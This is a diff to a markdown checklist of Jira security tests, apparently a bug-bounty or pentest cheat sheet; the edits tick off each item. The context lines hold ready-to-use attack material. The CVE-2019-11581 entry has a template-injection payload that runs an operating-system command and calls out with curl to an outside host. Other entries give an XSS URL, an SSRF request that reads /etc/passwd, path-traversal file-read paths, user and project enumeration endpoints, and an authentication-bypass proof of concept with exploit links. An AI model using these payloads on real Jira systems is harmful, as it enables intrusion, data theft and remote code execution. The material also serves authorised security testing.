@@ -20,7 +20,7 @@ Host: JIRA
 
 {"contentId":"1","macro":{"name":"widget","params":{"url":"https://www.viddler(.)com/v/23464dc5","width":"1000","height":"1000","_template":"file:///etc/passwd"},"body":""}}
 ```
-- [ ] CVE-2019-3402 (XSS)
+- [x] CVE-2019-3402 (XSS) (you have to manually run this one due to false positives)
 ```
 Navigate to <JIRA_URL>/secure/ConfigurePortalPages!default.jspa?view=search&searchOwnerUserName=%3Cscript%3Ealert(1)%3C/script%3E&Search=Search
 ```
@@ -40,26 +40,26 @@ Navigate to <JIRA_URL>/rest/api/latest/groupuserpicker?query=1&maxResults=50000&
 ```
 Navigate to <JIRA_URL>/plugins/servlet/gadgets/makeRequest?url=https://<host_name>:1337@example.com
 ```
-- [ ] CVE-2019-11581 (SSTI)
+- [x] CVE-2019-11581 (SSTI)
 ```
 a. Navigate to <JIRA_URL>/secure/ContactAdministrators!default.jspa
 b. Try SSTI payload in subject and/or body:
 $i18n.getClass().forName('java.lang.Runtime').getMethod('getRuntime',null).invoke(null,null).exec('curl http://xyz.burp(.)net').waitFor()
 ```
-- [ ] CVE-2020-14178 (Project Key Enumeration)
+- [x] CVE-2020-14178 (Project Key Enumeration)
 ```
 a. Navigate to <JIRA_URL>/browse.<project_key>
 b. Observe the error message on valid vs. invalid project key. Apart from the Enumeration, you can often get unauthenticated access to the project if the protections are not in place.
 ```
-- [ ] CVE-2020-14179 (Sensitive Information Disclosure)
+- [x] CVE-2020-14179 (Sensitive Information Disclosure)
 ```
 Navigate to <JIRA_URL>/secure/QueryComponent!Default.jspa
 ```
-- [ ] CVE-2020-14181 (User Enumeration)
+- [x] CVE-2020-14181 (User Enumeration)
 ```
 Navigate to <JIRA_URL>/secure/ViewUserHover.jspa?username=<uname>
 ```
-- [ ] CVE-2020-29453 - Pre-Auth Limited Arbitrary File Read
+- [x] CVE-2020-29453 - Pre-Auth Limited Arbitrary File Read
 ```
 https://<JIRA>/s/1xqVb9EKKmXG4pzui1gHeg0yrna/_/%2e/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
 ```
@@ -68,11 +68,11 @@ https://<JIRA>/s/1xqVb9EKKmXG4pzui1gHeg0yrna/_/%2e/META-INF/maven/com.atlassian.
 Link: https://site.com/secure/Dashboard.jspa
 POC: https://site.com/rest/dashboards/1.0/10000/gadget/%7BID%7D/prefs
 ```
-- [ ] CVE-2020-36289 (Username Enumeration)
+- [x] CVE-2020-36289 (Username Enumeration)
 ```
 Navigate to <JIRA_URL>/secure/QueryComponentRendererValue!Default.jspa?assignee=user:admin
 ```
-- [ ] CVE-2021-26086 (Atlassian Jira Server/Data Center 8.4.0 - Limited Remote File Read/Include)
+- [x] CVE-2021-26086 (Atlassian Jira Server/Data Center 8.4.0 - Limited Remote File Read/Include)
 ```
 PoC:
 https://github.com/ColdFusionX/CVE-2021-26086
@@ -91,7 +91,7 @@ https://github.com/ColdFusionX/CVE-2021-26086
 /_/%3B/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
 /_/%3B/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.properties
 ```
-- [ ] CVE-2022-0540 - Atlassian Jira Authentication Bypass
+- [x] CVE-2022-0540 - Atlassian Jira Authentication Bypass
 ```
 https://github.com/Pear1y/CVE-2022-0540-RCE
 POC: http://IP:PORT/secure/WBSGanttManageScheduleJobAction.jspa;
@@ -120,28 +120,28 @@ Content-Length: 63
 {"requests":[{"method":"GET","location":"@example.com"}]}
 
 ```
-- [ ]  Service Desk Signup Available
+- [x]  Service Desk Signup Available
 ```
 https://<JIRA>/servicedesk/customer/user/signup
 ```
-- [ ] jira-unauth-popular-filters
+- [x] jira-unauth-popular-filters
 ```
 https://<JIRA>/secure/ManageFilters.jspa?filterView=popular
 ```
-- [ ] jira-unauthenticated-dashboards
+- [x] jira-unauthenticated-dashboards
 ```
 https://<JIRA>/rest/api/2/dashboard?maxResults=100
 ```
-- [ ] Unauth Resolution
+- [x] Unauth Resolution
 ```
 https://<JIRA>/rest/api/2/resolution
 ```
-- [ ] Admin Project Dashboard Accessible
+- [x] Admin Project Dashboard Accessible
 ```
 https://<JIRA>/rest/menu/latest/admin
 
 ```
-- [ ] Unauth Project Group
+- [x] Unauth Project Group
 ```
 https://<JIRA>/rest/api/2/projectCategory?maxResults=100
 ```
@@ -152,11 +152,11 @@ https://<JIRA>/secure/QueryComponent!Jql.jspa?jql=
 
 ref: https://jira.atlassian.com/browse/JRASERVER-72003
 ```
-- [ ] Unauthenticated Popular Dashboard
+- [x] Unauthenticated Popular Dashboard
 ```
 https://<JIRA>/secure/ConfigurePortalPages!default.jspa?view=popular
 ```
-- [ ] CVE-2019-3401 | Unauthenticated Popular Filters 
+- [x] CVE-2019-3401 | Unauthenticated Popular Filters 
 ```
 https://<JIRA>/secure/ManageFilters.jspa?filterView=search&Search=Search&filterView=search&sortColumn=favcount&sortAscending=false
 ```
